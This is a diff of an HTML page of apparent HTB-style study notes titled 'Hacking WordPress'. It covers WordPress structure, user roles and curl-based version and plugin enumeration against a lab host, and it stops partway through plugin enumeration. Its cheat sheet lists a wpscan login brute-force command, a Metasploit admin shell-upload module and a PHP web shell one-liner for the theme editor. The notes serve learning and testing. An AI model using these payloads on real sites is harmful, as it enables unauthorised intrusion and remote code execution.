@@ -25,6 +25,8 @@
   <meta name="author" content="Aymane Elouafi">
   <meta name="robots" content="index, follow, max-image-preview:large">
   <meta name="google-site-verification" content="P6WC3YGSehH9r2o-Lon_-tKZGpFiOWJjHD41vtJqLsk">
+  <meta name="theme-color" content="#faf9f6">
+  <meta name="color-scheme" content="light">
   <link rel="canonical" href="https://aymaneelouafi.me/wordpress.html">
   <link rel="icon" href="/favicon.ico" sizes="48x48">
   <link rel="icon" href="/favicon.svg" type="image/svg+xml">
@@ -104,163 +106,181 @@
 
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/style.css?v=f8c0f41403">
-  <script defer src="/menu.js?v=f8c0f41403"></script>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:ital,wght@0,400;0,500;0,600;1,400&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/style.css?v=62364b4f85">
+  <script defer src="/menu.js?v=62364b4f85"></script>
 </head>
-<body>
-  <div class="aurora" aria-hidden="true"><span class="b1"></span><span class="b2"></span><span class="b3"></span></div>
-  <div class="topbar">
-    <button class="menu-toggle" aria-label="Open menu" aria-expanded="false">☰ menu</button>
-    <a class="topbar-home" href="/">~/aymane</a>
-  </div>
-  <div class="backdrop" id="backdrop"></div>
-  <aside class="sidebar" id="sidebar">
-    <div class="sidebar-inner">
-      <p class="sidebar-title">// methodology &amp; notes</p>
-    <details class="nav-phase nav-live" open>
-      <summary><span class="nav-num"><i class="live-dot" aria-hidden="true"></i></span><span class="nav-label">Live projects</span><span class="nav-count">3</span></summary>
-      <div class="nav-section">
-        <ul>
-          <li><a href="enterprise-network.html">Enterprise Network Lab</a></li>
-          <li><a href="recon-agent.html">AI Pentest Agent</a></li>
-          <li><a href="api-attack-detection.html">Web API Attack Detection with AI</a></li>
-        </ul>
-      </div>
-    </details>
-    <details class="nav-phase" open>
-      <summary><span class="nav-num">1</span><span class="nav-label">Information Gathering</span><span class="nav-count">13</span></summary>
-        <div class="nav-section">
-          <span class="nav-sec-title">Host Discovery &amp; Port Scanning</span>
-          <ul>
-            <li><a href="nmap.html">Network Enumeration with Nmap</a></li>
-          </ul>
-        </div>
-        <div class="nav-section">
-          <span class="nav-sec-title">Service Enumeration / Footprinting</span>
-          <ul>
-            <li><a href="nfs.html">Footprinting NFS</a></li>
-            <li><a href="ftp.html">Footprinting FTP</a></li>
-            <li><a href="dns.html">Footprinting DNS</a></li>
-            <li><a href="smtp.html">Footprinting SMTP</a></li>
-            <li><a href="imap-pop3.html">Footprinting IMAP / POP3</a></li>
-            <li><a href="snmp.html">Footprinting SNMP</a></li>
-            <li><a href="mysql.html">Footprinting MySQL</a></li>
-            <li><a href="mssql.html">Footprinting MSSQL</a></li>
-            <li><a href="oracle-tns.html">Footprinting Oracle TNS</a></li>
-            <li><a href="ipmi.html">Footprinting IPMI</a></li>
-            <li><a href="windows-remote-management.html">Footprinting Windows Remote Management (RDP, WinRM, WMI)</a></li>
-            <li><a href="linux-remote-management.html">Footprinting Linux Remote Management (SSH, Rsync, R-Services)</a></li>
-          </ul>
-        </div>
-        <div class="nav-section empty"><span class="nav-sec-title">Web Recon<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">2</span><span class="nav-label">Vulnerability Assessment</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Known Vulnerabilities (version → CVE)<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Web Vulnerabilities<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Misconfigurations &amp; Default Credentials<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase" open>
-      <summary><span class="nav-num">3</span><span class="nav-label">Exploitation</span><span class="nav-count">1</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Service / Network Exploitation<em>soon</em></span></div>
-        <div class="nav-section">
-          <span class="nav-sec-title">Web Exploitation</span>
-          <ul>
-            <li><a href="wordpress.html" class="current">Hacking WordPress</a></li>
-          </ul>
-        </div>
-        <div class="nav-section empty"><span class="nav-sec-title">Password Attacks<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">4</span><span class="nav-label">Post-Exploitation</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Local Enumeration<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Privilege Escalation (Linux / Windows)<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Looting &amp; Credential Hunting<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">5</span><span class="nav-label">Lateral Movement</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Pivoting &amp; Tunneling<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Credential Reuse &amp; Pass-the-Hash<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">6</span><span class="nav-label">Active Directory</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">AD Enumeration<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">AD Attacks<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Domain Dominance &amp; Lateral Movement<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase nav-projects">
-      <summary><span class="nav-num">▣</span><span class="nav-label">Projects</span><span class="nav-count">4</span></summary>
-      <div class="nav-section">
-        <ul>
-          <li><a href="enterprise-lab-part1.html">Enterprise Lab, Part 1 — pfSense, VLANs, a DMZ and a Suricata IDS</a></li>
-          <li><a href="cloud-soc-aws.html">Cloud-Native SOC on AWS — Purple Teaming &amp; Detection Engineering</a></li>
-          <li><a href="proxmox-ceph-vxlan.html">Hyper-Converged Proxmox Cluster — Ceph, VXLAN &amp; Grafana</a></li>
-          <li><a href="proxmox-ha-cluster.html">High-Availability Proxmox VE Cluster with Shared NAS</a></li>
-        </ul>
-      </div>
-    </details>
-    <details class="nav-phase nav-walk">
-      <summary><span class="nav-num">★</span><span class="nav-label">HTB Walkthroughs</span><span class="nav-count">1</span></summary>
-      <div class="nav-section">
-        <ul>
-          <li><a href="cap.html">Cap - HTB Walkthrough</a></li>
-        </ul>
-      </div>
-    </details>
+<body class="page-doc">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="site-header-inner">
+      <button class="menu-toggle" type="button" aria-controls="sidebar" aria-expanded="false" aria-label="Open the notes menu"><svg viewBox="0 0 20 20" width="20" height="20" aria-hidden="true"><path d="M3 5.5h14M3 10h14M3 14.5h14" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/></svg></button>
+      <a class="brand" href="/"><svg class="brand-mark" viewBox="0 0 100 100" aria-hidden="true"><rect width="100" height="100" rx="22"/><path d="M29 79 L50 21 L71 79 M37.5 60 L62.5 60"/></svg><span>Aymane Elouafi</span></a>
+      <nav class="site-nav" aria-label="Main">
+        <a href="/#projects">Projects</a>
+        <a href="/#notes">Notes</a>
+        <a class="ext" href="https://github.com/aymane-elouafi" target="_blank" rel="noopener">GitHub</a>
+        <a class="ext" href="https://www.linkedin.com/in/aymane-elouafi" target="_blank" rel="noopener">LinkedIn</a>
+      </nav>
     </div>
+  </header>
+  <div class="doc-shell">
+  <aside class="sidebar" id="sidebar" aria-label="Notes">
+    <div class="sidebar-head">
+      <span>Notes</span>
+      <button class="sidebar-close" type="button" aria-label="Close the notes menu"><svg viewBox="0 0 20 20" width="20" height="20" aria-hidden="true"><path d="M5 5l10 10M15 5L5 15" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/></svg></button>
+    </div>
+    <nav class="sidebar-inner" aria-label="All notes">
+      <details class="nav-group nav-live" open>
+        <summary><span class="nav-num"><span class="live-dot" aria-hidden="true"></span></span><span class="nav-label">Live projects</span><span class="nav-count">3</span></summary>
+        <ul>
+          <li><a href="/enterprise-network.html">Enterprise Network Lab</a></li>
+          <li><a href="/recon-agent.html">AI Pentest Agent</a></li>
+          <li><a href="/api-attack-detection.html">Web API Attack Detection with AI</a></li>
+        </ul>
+      </details>
+      <p class="nav-title">Methodology</p>
+      <details class="nav-group" open>
+        <summary><span class="nav-num">01</span><span class="nav-label">Information Gathering</span><span class="nav-count">13</span></summary>
+        <p class="nav-sec">Host Discovery &amp; Port Scanning</p>
+        <ul>
+          <li><a href="/nmap.html">Network Enumeration with Nmap</a></li>
+        </ul>
+        <p class="nav-sec">Service Enumeration / Footprinting</p>
+        <ul>
+          <li><a href="/nfs.html">NFS</a></li>
+          <li><a href="/ftp.html">FTP</a></li>
+          <li><a href="/dns.html">DNS</a></li>
+          <li><a href="/smtp.html">SMTP</a></li>
+          <li><a href="/imap-pop3.html">IMAP / POP3</a></li>
+          <li><a href="/snmp.html">SNMP</a></li>
+          <li><a href="/mysql.html">MySQL</a></li>
+          <li><a href="/mssql.html">MSSQL</a></li>
+          <li><a href="/oracle-tns.html">Oracle TNS</a></li>
+          <li><a href="/ipmi.html">IPMI</a></li>
+          <li><a href="/windows-remote-management.html">Windows Remote Management (RDP, WinRM, WMI)</a></li>
+          <li><a href="/linux-remote-management.html">Linux Remote Management (SSH, Rsync, R-Services)</a></li>
+        </ul>
+      </details>
+      <div class="nav-group nav-empty"><span class="nav-num">02</span><span class="nav-label">Vulnerability Assessment</span><span class="nav-soon">soon</span></div>
+      <details class="nav-group" open>
+        <summary><span class="nav-num">03</span><span class="nav-label">Exploitation</span><span class="nav-count">1</span></summary>
+        <p class="nav-sec">Web Exploitation</p>
+        <ul>
+          <li><a href="/wordpress.html" aria-current="page">Hacking WordPress</a></li>
+        </ul>
+      </details>
+      <div class="nav-group nav-empty"><span class="nav-num">04</span><span class="nav-label">Post-Exploitation</span><span class="nav-soon">soon</span></div>
+      <div class="nav-group nav-empty"><span class="nav-num">05</span><span class="nav-label">Lateral Movement</span><span class="nav-soon">soon</span></div>
+      <div class="nav-group nav-empty"><span class="nav-num">06</span><span class="nav-label">Active Directory</span><span class="nav-soon">soon</span></div>
+      <p class="nav-title">More</p>
+      <details class="nav-group">
+        <summary><span class="nav-num"></span><span class="nav-label">Project write-ups</span><span class="nav-count">4</span></summary>
+        <ul>
+          <li><a href="/enterprise-lab-part1.html">Enterprise Lab, Part 1 — pfSense, VLANs, a DMZ and a Suricata IDS</a></li>
+          <li><a href="/cloud-soc-aws.html">Cloud-Native SOC on AWS — Purple Teaming &amp; Detection Engineering</a></li>
+          <li><a href="/proxmox-ceph-vxlan.html">Hyper-Converged Proxmox Cluster — Ceph, VXLAN &amp; Grafana</a></li>
+          <li><a href="/proxmox-ha-cluster.html">High-Availability Proxmox VE Cluster with Shared NAS</a></li>
+        </ul>
+      </details>
+      <details class="nav-group">
+        <summary><span class="nav-num"></span><span class="nav-label">Walkthroughs</span><span class="nav-count">1</span></summary>
+        <ul>
+          <li><a href="/cap.html">Cap - HTB Walkthrough</a></li>
+        </ul>
+      </details>
+    </nav>
   </aside>
-  <main class="container post">
-
-    <a class="back" href="/">← cd ..</a>
-
-    <span class="series-label">Web Attacks</span>
-    <h1>Hacking WordPress</h1>
-    <p class="post-meta">2026-11-01 · #htb #web #wordpress #cms #wpscan #lfi #rce #enumeration</p>
-
-    <input id="post-search" class="search post-search" type="text"
-           placeholder="search in this post...  (Enter = next, Shift+Enter = previous, Esc = clear)"
-           autocomplete="off">
-    <p id="post-search-count" class="search-count" hidden></p>
-
-  <details class="cheatsheet">
-    <summary><span class="arrow">&#9656;</span> Cheat sheet &mdash; useful commands</summary>
-    <div class="cheat-body">
-      <div class="cheat-row">
-        <code>curl -s http://&lt;target&gt; | grep '&lt;meta name="generator"'</code>
-        <span>Identify the WordPress core version</span>
-      </div>
-      <div class="cheat-row">
-        <code>curl http://&lt;target&gt;/wp-json/wp/v2/users | jq</code>
-        <span>Enumerate users via the REST API</span>
-      </div>
-      <div class="cheat-row">
-        <code>curl -s -I 'http://&lt;target&gt;/?author=1'</code>
-        <span>Enumerate a user by author ID</span>
-      </div>
-      <div class="cheat-row">
-        <code>wpscan --url http://&lt;target&gt; --enumerate --api-token &lt;TOKEN&gt;</code>
-        <span>Full scan: version, plugins, themes, users, vulns</span>
-      </div>
-      <div class="cheat-row">
-        <code>wpscan --password-attack xmlrpc -U &lt;users&gt; -P &lt;wordlist&gt; --url http://&lt;target&gt;</code>
-        <span>Brute force logins (fast, via xmlrpc)</span>
-      </div>
-      <div class="cheat-row">
-        <code>msf&gt; use exploit/unix/webapp/wp_admin_shell_upload</code>
-        <span>Admin creds → reverse shell</span>
-      </div>
-      <div class="cheat-row">
-        <code>Theme Editor → 404.php → &lt;?php system($_GET['cmd']); ?&gt;</code>
-        <span>Manual RCE as admin</span>
-      </div>
-    </div>
-  </details>
-
-
-
-    <article id="content">
-<h2>WordPress Overview</h2>
+  <div class="backdrop" id="backdrop" hidden></div>
+    <main id="main" class="doc">
+      <header class="doc-head">
+        <nav class="crumbs" aria-label="Breadcrumb"><a href="/">Home</a><span aria-hidden="true">/</span><a href="/#notes">Notes</a><span aria-hidden="true">/</span><span>Web Attacks</span></nav>
+        <h1>Hacking WordPress</h1>
+        <p class="doc-dek">Enumerating WordPress (core version, plugins, themes, users), WPScan, exploiting a vulnerable plugin (Mail Masta LFI), brute-forcing logins, and RCE via the theme editor and Metasploit.</p>
+        <p class="doc-meta"><time datetime="2026-11-01">1 Nov 2026</time><span>10 min read</span></p>
+      </header>
+      <aside class="doc-rail" aria-label="On this page">
+        <details class="toc" open>
+          <summary>On this page</summary>
+          <div class="toc-search">
+            <svg viewBox="0 0 20 20" width="16" height="16" aria-hidden="true"><circle cx="8.5" cy="8.5" r="5.5" fill="none" stroke="currentColor" stroke-width="1.6"/><path d="M13 13l4 4" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/></svg>
+            <input id="post-search" type="search" placeholder="Find in this note" aria-label="Find in this note" autocomplete="off">
+            <p id="post-search-count" class="search-count" aria-live="polite" hidden></p>
+          </div>
+          <ol class="toc-list">
+            <li class="toc-l2"><a href="#wordpress-overview">WordPress Overview</a></li>
+            <li class="toc-l3"><a href="#what-is-a-cms">What is a CMS?</a></li>
+            <li class="toc-l3"><a href="#the-2-key-components-of-a-cms">The 2 key components of a CMS</a></li>
+            <li class="toc-l2"><a href="#wordpress-structure">WordPress Structure</a></li>
+            <li class="toc-l3"><a href="#default-wordpress-file-structure">Default WordPress File Structure</a></li>
+            <li class="toc-l3"><a href="#key-wordpress-files">Key WordPress Files</a></li>
+            <li class="toc-l3"><a href="#wordpress-configuration-file">WordPress Configuration File</a></li>
+            <li class="toc-l3"><a href="#key-wordpress-directories">Key WordPress Directories</a></li>
+            <li class="toc-l2"><a href="#wordpress-user-roles">WordPress User Roles</a></li>
+            <li class="toc-l2"><a href="#wordpress-core-version-enumeration">WordPress Core Version Enumeration</a></li>
+            <li class="toc-l2"><a href="#plugins-and-themes-enumeration">Plugins and Themes Enumeration</a></li>
+            <li class="toc-l2"><a href="#directory-indexing">Directory Indexing</a></li>
+            <li class="toc-l2"><a href="#user-enumeration">User Enumeration</a></li>
+            <li class="toc-l3"><a href="#first-method-author-id">First Method — author ID</a></li>
+            <li class="toc-l3"><a href="#second-method-json-endpoint">Second Method — JSON endpoint</a></li>
+            <li class="toc-l2"><a href="#login-xmlrpc">Login / xmlrpc</a></li>
+            <li class="toc-l2"><a href="#wpscan">WPScan</a></li>
+            <li class="toc-l2"><a href="#exploiting-a-vulnerable-plugin-lfi">Exploiting a Vulnerable Plugin (LFI)</a></li>
+            <li class="toc-l2"><a href="#attacking-wordpress-users-brute-force">Attacking WordPress Users — brute force</a></li>
+            <li class="toc-l2"><a href="#rce-via-the-theme-editor">RCE via the Theme Editor</a></li>
+            <li class="toc-l2"><a href="#attacking-wordpress-with-metasploit">Attacking WordPress with Metasploit</a></li>
+            <li class="toc-l2"><a href="#wordpress-hardening">WordPress Hardening</a></li>
+            <li class="toc-l3"><a href="#perform-regular-updates">Perform Regular Updates</a></li>
+            <li class="toc-l3"><a href="#plugin-and-theme-management">Plugin and Theme Management</a></li>
+            <li class="toc-l3"><a href="#enhance-wordpress-security">Enhance WordPress Security</a></li>
+            <li class="toc-l3"><a href="#user-management">User Management</a></li>
+            <li class="toc-l3"><a href="#configuration-management">Configuration Management</a></li>
+          </ol>
+        </details>
+      </aside>
+      <div class="doc-body">
+      <details class="cheatsheet" open>
+        <summary><h2>Quick reference</h2><span class="cheat-count">7 commands</span></summary>
+        <div class="cheat-body">
+          <div class="cheat-row">
+            <code>curl -s http://&lt;target&gt; | grep '&lt;meta name="generator"'</code>
+            <span class="cheat-desc">Identify the WordPress core version</span>
+            <button class="copy-btn" type="button" data-copy="curl -s http://&lt;target&gt; | grep '&lt;meta name=&quot;generator&quot;'" aria-label="Copy: curl -s http://&lt;target&gt; | grep '&lt;meta name=&quot;generator&quot;'">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>curl http://&lt;target&gt;/wp-json/wp/v2/users | jq</code>
+            <span class="cheat-desc">Enumerate users via the REST API</span>
+            <button class="copy-btn" type="button" data-copy="curl http://&lt;target&gt;/wp-json/wp/v2/users | jq" aria-label="Copy: curl http://&lt;target&gt;/wp-json/wp/v2/users | jq">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>curl -s -I 'http://&lt;target&gt;/?author=1'</code>
+            <span class="cheat-desc">Enumerate a user by author ID</span>
+            <button class="copy-btn" type="button" data-copy="curl -s -I 'http://&lt;target&gt;/?author=1'" aria-label="Copy: curl -s -I 'http://&lt;target&gt;/?author=1'">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>wpscan --url http://&lt;target&gt; --enumerate --api-token &lt;TOKEN&gt;</code>
+            <span class="cheat-desc">Full scan: version, plugins, themes, users, vulns</span>
+            <button class="copy-btn" type="button" data-copy="wpscan --url http://&lt;target&gt; --enumerate --api-token &lt;TOKEN&gt;" aria-label="Copy: wpscan --url http://&lt;target&gt; --enumerate --api-token &lt;TOKEN&gt;">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>wpscan --password-attack xmlrpc -U &lt;users&gt; -P &lt;wordlist&gt; --url http://&lt;target&gt;</code>
+            <span class="cheat-desc">Brute force logins (fast, via xmlrpc)</span>
+            <button class="copy-btn" type="button" data-copy="wpscan --password-attack xmlrpc -U &lt;users&gt; -P &lt;wordlist&gt; --url http://&lt;target&gt;" aria-label="Copy: wpscan --password-attack xmlrpc -U &lt;users&gt; -P &lt;wordlist&gt; --url http://&lt;target&gt;">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>msf&gt; use exploit/unix/webapp/wp_admin_shell_upload</code>
+            <span class="cheat-desc">Admin creds → reverse shell</span>
+            <button class="copy-btn" type="button" data-copy="msf&gt; use exploit/unix/webapp/wp_admin_shell_upload" aria-label="Copy: msf&gt; use exploit/unix/webapp/wp_admin_shell_upload">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>Theme Editor → 404.php → &lt;?php system($_GET['cmd']); ?&gt;</code>
+            <span class="cheat-desc">Manual RCE as admin</span>
+            <button class="copy-btn" type="button" data-copy="Theme Editor → 404.php → &lt;?php system($_GET['cmd']); ?&gt;" aria-label="Copy: Theme Editor → 404.php → &lt;?php system($_GET['cmd']); ?&gt;">Copy</button>
+          </div>
+        </div>
+      </details>
+        <article id="content" class="prose">
+<h2 id="wordpress-overview">WordPress Overview<a class="anchor" href="#wordpress-overview" aria-label="Link to this section">#</a></h2>
 <ul>
 <li><strong>WordPress</strong> = the most popular open-source <strong>CMS (Content Management System)</strong> — powers nearly <strong>one-third of all websites</strong> in the world.</li>
 <li>Used for many purposes: blogs, forums, e-commerce, project management, document management, and more.</li>
@@ -274,22 +294,22 @@
 <li><strong>Tech stack:</strong> written in <strong>PHP</strong>, usually runs on <strong>Apache</strong>, with <strong>MySQL</strong> as the backend database.</li>
 <li>Many hosting companies offer WordPress as a one-click option and even handle backend tasks like security updates.</li>
 </ul>
-<p><strong>What is a CMS?</strong></p>
+<h3 id="what-is-a-cms">What is a CMS?<a class="anchor" href="#what-is-a-cms" aria-label="Link to this section">#</a></h3>
 <ul>
 <li>A tool to build a website <strong>without coding everything from scratch</strong> (or knowing how to code at all).</li>
 <li>Does the &quot;heavy lifting&quot; on the infrastructure side → you focus on <strong>design and content</strong> instead of backend plumbing.</li>
 <li>Most provide a <strong>WYSIWYG editor</strong> (&quot;What You See Is What You Get&quot;) — edit content like you would in Microsoft Word.</li>
 <li>Media (photos/videos) uploaded through a <strong>media library interface</strong>, instead of manually via FTP/SFTP.</li>
 </ul>
-<p><strong>The 2 key components of a CMS</strong></p>
+<h3 id="the-2-key-components-of-a-cms">The 2 key components of a CMS<a class="anchor" href="#the-2-key-components-of-a-cms" aria-label="Link to this section">#</a></h3>
 <ul>
 <li><strong>CMA (Content Management Application)</strong> = the <strong>front-facing interface</strong> where users add/manage content.</li>
 <li><strong>CDA (Content Delivery Application)</strong> = the <strong>backend</strong> that takes CMA input and assembles it into the finished, working website.</li>
 </ul>
-<h2>WordPress Structure</h2>
-<h3>Default WordPress File Structure</h3>
+<h2 id="wordpress-structure">WordPress Structure<a class="anchor" href="#wordpress-structure" aria-label="Link to this section">#</a></h2>
+<h3 id="default-wordpress-file-structure">Default WordPress File Structure<a class="anchor" href="#default-wordpress-file-structure" aria-label="Link to this section">#</a></h3>
 <p>WordPress can be installed on a Windows, Linux, or Mac OSX host. We will focus on a default WordPress installation on an Ubuntu Linux web server. WordPress requires a fully installed and configured LAMP stack (Linux, Apache HTTP Server, MySQL database, and PHP) before installation on a Linux host. After installation, all WordPress supporting files and directories will be accessible in the webroot located at <code>/var/www/html</code>.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ tree -L 1 /var/www/html
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> tree -L 1 /var/www/html</span>
 .
 ├── index.php
 ├── license.txt
@@ -311,8 +331,8 @@
 ├── wp-signup.php
 ├── wp-trackback.php
 └── xmlrpc.php
-</code></pre>
-<h3>Key WordPress Files</h3>
+</code></pre></div>
+<h3 id="key-wordpress-files">Key WordPress Files<a class="anchor" href="#key-wordpress-files" aria-label="Link to this section">#</a></h3>
 <p>The root directory of WordPress contains files that are needed to configure WordPress to function correctly.</p>
 <ul>
 <li><code>index.php</code> is the homepage of WordPress.</li>
@@ -327,9 +347,9 @@
 </li>
 <li><code>xmlrpc.php</code> is a file representing a feature of WordPress that enables data to be transmitted with HTTP acting as the transport mechanism and XML as the encoding mechanism. This type of communication has been replaced by the WordPress <a href="https://developer.wordpress.org/rest-api/reference">REST API</a>.</li>
 </ul>
-<h3>WordPress Configuration File</h3>
+<h3 id="wordpress-configuration-file">WordPress Configuration File<a class="anchor" href="#wordpress-configuration-file" aria-label="Link to this section">#</a></h3>
 <p>The <code>wp-config.php</code> file contains information required by WordPress to connect to the database, such as the database name, host, username and password, authentication keys and salts, and the database table prefix. It can also be used to activate DEBUG mode.</p>
-<pre><code class="language-php">&lt;?php
+<div class="codeblock"><div class="code-head"><span>PHP</span><button class="copy-btn" type="button">Copy</button></div><pre><code class="language-php">&lt;?php
 /** &lt;SNIP&gt; */
 /** The name of the database for WordPress */
 define( &#39;DB_NAME&#39;, &#39;database_name_here&#39; );
@@ -363,19 +383,19 @@ if ( ! defined( &#39;ABSPATH&#39; ) ) {
 
 /** Sets up WordPress vars and included files. */
 require_once ABSPATH . &#39;wp-settings.php&#39;;
-</code></pre>
-<h3>Key WordPress Directories</h3>
+</code></pre></div>
+<h3 id="key-wordpress-directories">Key WordPress Directories<a class="anchor" href="#key-wordpress-directories" aria-label="Link to this section">#</a></h3>
 <p>The <code>wp-content</code> folder is the main directory where plugins and themes are stored. The subdirectory <code>uploads/</code> is usually where any files uploaded to the platform are stored. These should be carefully enumerated as they may contain sensitive data that could lead to remote code execution or exploitation of other vulnerabilities.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ tree -L 1 /var/www/html/wp-content
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> tree -L 1 /var/www/html/wp-content</span>
 .
 ├── index.php
 ├── plugins
 └── themes
-</code></pre>
+</code></pre></div>
 <p><code>wp-includes</code> contains everything except for the administrative components and the themes. This is where core files are stored, such as certificates, fonts, JavaScript files, and widgets.</p>
-<h2>WordPress User Roles</h2>
+<h2 id="wordpress-user-roles">WordPress User Roles<a class="anchor" href="#wordpress-user-roles" aria-label="Link to this section">#</a></h2>
 <p>There are five types of users in a standard WordPress installation.</p>
-<table>
+<div class="table-wrap"><table>
 <thead>
 <tr>
 <th>Role</th>
@@ -402,44 +422,44 @@ require_once ABSPATH . &#39;wp-settings.php&#39;;
 <td>Subscriber</td>
 <td>Normal users who can browse posts and edit their profiles.</td>
 </tr>
-</tbody></table>
+</tbody></table></div>
 <p>Gaining access as an administrator is usually needed to obtain code execution on the server. However, editors and authors might have access to certain vulnerable plugins that normal users do not.</p>
-<h2>WordPress Core Version Enumeration</h2>
+<h2 id="wordpress-core-version-enumeration">WordPress Core Version Enumeration<a class="anchor" href="#wordpress-core-version-enumeration" aria-label="Link to this section">#</a></h2>
 <p>The first and easiest step is reviewing the page source code (<code>CTRL + U</code>). We can search for the <code>meta generator</code> tag, or use <code>cURL</code> with <code>grep</code> from the command line.</p>
-<pre><code class="language-html">&lt;meta name=&quot;generator&quot; content=&quot;WordPress 5.3.3&quot; /&gt;
-</code></pre>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl -s -X GET http://blog.inlanefreight.com | grep &#39;&lt;meta name=&quot;generator&quot;&#39;
+<div class="codeblock"><div class="code-head"><span>HTML</span><button class="copy-btn" type="button">Copy</button></div><pre><code class="language-html">&lt;meta name=&quot;generator&quot; content=&quot;WordPress 5.3.3&quot; /&gt;
+</code></pre></div>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl -s -X GET http://blog.inlanefreight.com | grep &#39;&lt;meta name=&quot;generator&quot;&#39;</span>
 
 &lt;meta name=&quot;generator&quot; content=&quot;WordPress 5.3.3&quot; /&gt;
-</code></pre>
+</code></pre></div>
 <p>Links to CSS and JS files can also leak the version via the <code>?ver=</code> query string:</p>
-<pre><code class="language-html">&lt;link rel=&#39;stylesheet&#39; id=&#39;bootstrap-css&#39; href=&#39;http://blog.inlanefreight.com/wp-content/themes/ben_theme/css/bootstrap.css?ver=5.3.3&#39; type=&#39;text/css&#39; media=&#39;all&#39; /&gt;
+<div class="codeblock"><div class="code-head"><span>HTML</span><button class="copy-btn" type="button">Copy</button></div><pre><code class="language-html">&lt;link rel=&#39;stylesheet&#39; id=&#39;bootstrap-css&#39; href=&#39;http://blog.inlanefreight.com/wp-content/themes/ben_theme/css/bootstrap.css?ver=5.3.3&#39; type=&#39;text/css&#39; media=&#39;all&#39; /&gt;
 &lt;script type=&#39;text/javascript&#39; src=&#39;http://blog.inlanefreight.com/wp-content/plugins/mail-masta/lib/subscriber.js?ver=5.3.3&#39;&gt;&lt;/script&gt;
-</code></pre>
+</code></pre></div>
 <p>In older WordPress versions, another source for version information is the <code>readme.html</code> file in the root directory.</p>
-<h2>Plugins and Themes Enumeration</h2>
+<h2 id="plugins-and-themes-enumeration">Plugins and Themes Enumeration<a class="anchor" href="#plugins-and-themes-enumeration" aria-label="Link to this section">#</a></h2>
 <p>We can find installed plugins and themes by filtering the source with <code>cURL</code>:</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl -s -X GET http://blog.inlanefreight.com | sed &#39;s/href=/\n/g&#39; | sed &#39;s/src=/\n/g&#39; | grep &#39;wp-content/plugins/*&#39; | cut -d&quot;&#39;&quot; -f2
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl -s -X GET http://blog.inlanefreight.com | sed &#39;s/href=/\n/g&#39; | sed &#39;s/src=/\n/g&#39; | grep &#39;wp-content/plugins/*&#39; | cut -d&quot;&#39;&quot; -f2</span>
 
 http://blog.inlanefreight.com/wp-content/plugins/wp-google-places-review-slider/public/css/wprev-public_combine.css?ver=6.1
 http://blog.inlanefreight.com/wp-content/plugins/mail-masta/lib/subscriber.js?ver=5.3.3
 http://blog.inlanefreight.com/wp-content/plugins/mail-masta/lib/jquery.validationEngine.js?ver=5.3.3
-</code></pre>
+</code></pre></div>
 <p>Not all plugins/themes can be discovered passively. For the rest, we actively request a path that may exist. If it exists we get a <code>301</code> redirect; if not, a <code>404 Not Found</code>.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl -I -X GET http://blog.inlanefreight.com/wp-content/plugins/mail-masta
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl -I -X GET http://blog.inlanefreight.com/wp-content/plugins/mail-masta</span>
